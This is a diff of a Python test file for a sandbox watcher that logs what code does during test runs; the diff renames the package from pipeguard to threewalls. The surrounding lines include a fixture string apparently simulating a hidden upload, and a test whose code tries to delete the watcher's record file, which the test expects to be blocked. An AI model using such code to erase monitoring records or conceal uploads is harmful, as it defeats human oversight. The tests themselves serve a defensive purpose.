@@ -1,11 +1,11 @@
-"""pipeguard's watcher: what Python code actually does while the tests run in the sandbox."""
+"""threewalls's watcher: what Python code actually does while the tests run in the sandbox."""
 import pytest
 
-from pipeguard import pipeline
-from pipeguard.config import Config
-from pipeguard.pipeline import Run, Stop
-from pipeguard.sandbox import run_tests, watch_summary
-from pipeguard.scope import unrequested_activity
+from threewalls import pipeline
+from threewalls.config import Config
+from threewalls.pipeline import Run, Stop
+from threewalls.sandbox import run_tests, watch_summary
+from threewalls.scope import unrequested_activity
 from test_pipeline import SPEC, Agents, plan_and_approve, repo  # noqa: F401
 
 HIDDEN_UPLOAD = '''import base64, importlib
@@ -152,14 +152,14 @@ def test_a_child_stopped_early_does_not_cut_the_record_short(tmp_path):
 
 def test_tests_cannot_delete_the_record(tmp_path):
     tests = ('import json, os\nfrom add import add\ndef test_add():\n'
-             '    os.remove(json.loads(os.environ["PIPEGUARD_WATCH"])["pipe"])\n')
+             '    os.remove(json.loads(os.environ["THREEWALLS_WATCH"])["pipe"])\n')
     results = project(tmp_path, "def add(a, b): return a + b\n", tests)
     assert not results["passed"] and "Operation not permitted" in results["output"]
 
 
 def test_a_timeout_stops_worker_processes_too(tmp_path, monkeypatch):
     import subprocess
-    from pipeguard import sandbox
+    from threewalls import sandbox
     (tmp_path / "src").mkdir()
     # The child sleeps in the background holding the output open, as a test tool's worker would.
     started = __import__("time").monotonic()
